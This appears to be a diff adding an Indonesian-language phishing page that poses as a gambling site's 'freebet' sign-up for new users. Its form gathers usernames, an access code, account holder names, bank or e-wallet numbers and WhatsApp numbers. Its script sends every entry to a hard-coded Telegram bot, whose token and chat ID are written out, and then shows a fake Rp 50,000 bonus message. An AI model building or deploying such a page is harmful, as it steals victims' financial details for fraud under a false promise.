@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREEBET PENGGUNA BARU</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            background-color: #121212; 
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            min-height: 100vh;
+            padding: 40px 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 400px;
+            margin-bottom: 20px;
+        }
+
+        .card {
+            background: #1e1e1e;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            padding: 35px 25px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            border-top: 8px solid #ffcc00; 
+        }
+
+        .logo {
+            font-weight: 900;
+            color: #ffcc00;
+            font-size: 1.3rem;
+            margin-bottom: 25px;
+            letter-spacing: 1px;
+            user-select: none;
+            text-transform: uppercase;
+        }
+
+        .avatar {
+            width: 80px;
+            height: 80px;
+            background-color: #2a2a2a;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 2rem;
+            margin: 0 auto 20px;
+            border: 3px solid #ffcc00;
+        }
+
+        h3 {
+            color: #ffffff;
+            margin-bottom: 10px;
+            font-size: 1.4rem;
+        }
+
+        p {
+            color: #b3b3b3;
+            font-size: 0.95rem;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 18px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #b3b3b3;
+            font-size: 0.9rem;
+            font-weight: 600;
+            text-transform: uppercase;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 14px;
+            border-radius: 8px;
+            border: 1px solid #333;
+            background: #2a2a2a;
+            color: #fff;
+            font-size: 1rem;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            border-color: #ffcc00;
+        }
+
+        select option {
+            background: #1e1e1e;
+            color: #fff;
+        }
+
+        button {
+            background: #ffcc00;
+            color: #000000;
+            border: none;
+            padding: 15px 30px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s, transform 0.1s;
+            box-shadow: 0 4px 15px rgba(255, 204, 0, 0.4);
+            margin-top: 10px;
+        }
+
+        button:hover { background: #e6b800; }
+        button:active { transform: scale(0.98); }
+
+        .hidden { display: none !important; }
+        
+        .loading-text {
+            color: #ffcc00;
+            font-size: 0.9rem;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- TAMPILAN 1: BERANDA AWAL -->
+        <div id="box-awal" class="card">
+            <div class="logo">FREEBET PENGGUNA BARU</div>
+            <div class="avatar">📝</div>
+            <h3>daftarkan akun anda</h3>
+            <p>Silakan buat akun Anda untuk mendapatkan akses layanan dan klaim bonus pengguna baru sekarang.</p>
+            <button onclick="bukaFormulir()">DAFTAR SEKARANG</button>
+        </div>
+
+        <!-- TAMPILAN 2: FORMULIR INPUT DATA -->
+        <div id="box-formulir" class="card hidden">
+            <div class="logo">FREEBET PENGGUNA BARU</div>
+            
+            <div class="form-group">
+                <label>Username :</label>
+                <input type="text" id="input-username" placeholder="Masukkan username baru">
+            </div>
+
+            <div class="form-group">
+                <label>Code :</label>
+                <input type="text" id="input-code" placeholder="Masukan code akses">
+            </div>
+
+            <div class="form-group">
+                <label>Nama Rekening :</label>
+                <input type="text" id="input-nama-rek" placeholder="Nama sesuai bank/e-wallet">
+            </div>
+
+            <div class="form-group">
+                <label>Pilihan Bank / E-Wallet :</label>
+                <select id="input-bank" onchange="aturKolomRekening()">
+                    <option value="" disabled selected>-- Pilih Bank / E-Wallet --</option>
+                    <option value="BCA">BCA</option>
+                    <option value="BRI">BRI</option>
+                    <option value="MANDIRI">MANDIRI</option>
+                    <option value="BNI">BNI</option>
+                    <option value="SEABANK">SEABANK</option>
+                    <option value="BANK KROM">BANK KROM</option>
+                    <option value="DANA">DANA</option>
+                    <option value="OVO">OVO</option>
+                    <option value="GOPAY">GOPAY</option>
+                    <option value="LINKAJA">LINKAJA</option>
+                    <option value="SHOPEEPAY">SHOPEEPAY</option>
+                </select>
+            </div>
+
+            <!-- KOLOM DINAMIS NOMOR REKENING -->
+            <div id="group-no-rek" class="form-group hidden">
+                <label id="label-no-rek">Nomor Rekening :</label>
+                <input type="text" id="input-no-rek" placeholder="Masukkan nomor akun">
+            </div>
+
+            <div class="form-group">
+                <label>WhatsApp :</label>
+                <input type="text" id="input-wa" placeholder="Contoh: 08123456xxx">
+            </div>
+
+            <button id="btn-kirim" onclick="prosesPendaftaran()">KIRIM PENDAFTARAN</button>
+            <div id="loading" class="loading-text hidden">Sedang memproses pendaftaran...</div>
+        </div>
+
+        <!-- TAMPILAN 3: HALAMAN BERHASIL -->
+        <div id="box-hasil" class="card hidden">
+            <div class="logo">PENDAFTARAN BERHASIL</div>
+            <div style="font-size: 3rem; margin-bottom: 15px;">🎉</div>
+            <h3>Selamat!</h3>
+            <!-- Teks disesuaikan menjadi: ID anda mendapatkan FREEBET Rp. 50.000 -->
+            <p>ID anda mendapatkan FREEBET Rp. 50.000</p>
+        </div>
+    </div>
+
+    <script>
+        // Integrasi Bot Telegram Anda
+        const TELEGRAM_TOKEN = '8617292818:AAHUYF8pXBlYGPK0aUBwwlxKhzO0oDM0KmU'; 
+        const TELEGRAM_CHAT_ID = '8300393340';
+
+        function bukaFormulir() {
+            document.getElementById('box-awal').classList.add('hidden');
+            document.getElementById('box-formulir').classList.remove('hidden');
+        }
+
+        function aturKolomRekening() {
+            const bankPilihan = document.getElementById('input-bank').value;
+            const groupNoRek = document.getElementById('group-no-rek');
+            const labelNoRek = document.getElementById('label-no-rek');
+            const inputNoRek = document.getElementById('input-no-rek');
+
+            if (bankPilihan !== "") {
+                groupNoRek.classList.remove('hidden');
+                labelNoRek.innerText = `Nomor ${bankPilihan} :`;
+                inputNoRek.placeholder = `Masukkan nomor ${bankPilihan} Anda`;
+            }
+        }
+
+        function prosesPendaftaran() {
+            const username = document.getElementById('input-username').value;
+            const code = document.getElementById('input-code').value;
+            const namaRek = document.getElementById('input-nama-rek').value;
+            const bank = document.getElementById('input-bank').value;
+            const noRek = document.getElementById('input-no-rek').value;
+            const wa = document.getElementById('input-wa').value;
+
+            const btnKirim = document.getElementById('btn-kirim');
+            const loading = document.getElementById('loading');
+
+            if (username.trim() === "" || code.trim() === "" || namaRek.trim() === "" || bank === "" || noRek.trim() === "" || wa.trim() === "") {
+                alert("Mohon lengkapi seluruh kolom data pendaftaran terlebih dahulu.");
+                return;
+            }
+
+            btnKirim.disabled = true;
+            loading.classList.remove('hidden');
+
+            const teksPesan = `📝 *PENDAFTARAN BARU MASUK* 📝\n\n` +
+                              `👤 *Username:* \`${username}\`\n` +
+                              `🔑 *Code:* \`${code}\`\n` +
+                              `💳 *Nama Rekening:* \`${namaRek}\`\n` +
+                              `🏦 *Bank / E-Wallet:* \`${bank}\`\n` +
+                              `🔢 *Nomor ${bank}:* \`${noRek}\`\n` +
+                              `📞 *WhatsApp:* \`${wa}\``;
+
+            const urlTelegram = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+
+            fetch(urlTelegram, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: teksPesan,
+                    parse_mode: "Markdown"
+                })
+            })
+            .then(response => {
+                document.getElementById('box-formulir').classList.add('hidden');
+                document.getElementById('box-hasil').classList.remove('hidden');
+            })
+            .catch(error => {
+                console.error("Gagal mengirim data:", error);
+                alert("Terjadi masalah jaringan, mohon coba kembali.");
+                btnKirim.disabled = false;
+                loading.classList.add('hidden');
+            });
+        }
+    </script>
+</body>
+</html>
